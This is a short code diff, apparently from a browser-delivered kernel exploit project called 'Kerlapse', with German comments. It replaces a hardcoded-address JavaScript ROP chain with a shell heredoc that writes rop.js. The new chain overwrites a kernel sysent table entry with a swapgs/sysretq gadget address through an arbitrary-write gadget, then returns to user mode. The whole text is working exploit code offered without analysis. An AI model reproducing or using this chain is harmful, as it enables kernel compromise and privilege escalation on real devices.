@@ -1,20 +1,26 @@
-const POP_RAX_RET    = 0xffffffff80498da9n;
-const POP_RBX_RET    = 0xffffffff80465641n;
-const WRITE_RBX_RAX  = 0xffffffff8048703fn; 
-const POP_RCX_RET    = 0xffffffff804993ban;
-const POP_R11_RET    = 0xffffffff81e97eb1n;
-const POP_RSP_RET    = 0xffffffff8049974an;
-const SWAPGS_SYSRETQ = 0xffffffff8045fd14n;
-
-function buildRopChain(targetWrite, valueToWrite, userRip, userStack) {
-    return [
-        POP_RBX_RET, targetWrite,
-        POP_RAX_RET, valueToWrite,
-        WRITE_RBX_RAX, 
-        0n, 0n, 0n, 0n, 0n, 
-        POP_RCX_RET, userRip,
-        POP_R11_RET, 0x202n,
-        POP_RSP_RET, userStack,
-        SWAPGS_SYSRETQ
-    ];
-}
+cat << 'EOF' > /mnt/kerlapse/js/rop.js
+window.KerlapseRop = {
+    buildChain: function(userRip, userRsp) {
+        let OFF = window.KerlapseOffsets;
+        let ropChain = new BigUint64Array(OFF.ARRAY_ELEMENTS);
+        
+        // 1. Schreibe die Adresse von SWAPGS_SYSRETQ in die Sysent-Table
+        ropChain[0] = OFF.POP_RBX;
+        ropChain[1] = OFF.TARGET_SYSENT_ENTRY; 
+        ropChain[2] = OFF.POP_RAX;
+        ropChain[3] = OFF.SWAPGS_SYSRETQ;
+        ropChain[4] = OFF.ARBITRARY_WRITE; // mov [rbx], rax
+        
+        // 2. Der saubere Exit
+        ropChain[5] = OFF.POP_RCX;
+        ropChain[6] = userRip; 
+        ropChain[7] = OFF.POP_R11;
+        ropChain[8] = 0x202n;
+        ropChain[9] = OFF.POP_RSP;
+        ropChain[10] = userRsp;
+        ropChain[11] = OFF.SWAPGS_SYSRETQ;
+        
+        return ropChain;
+    }
+};
+EOF
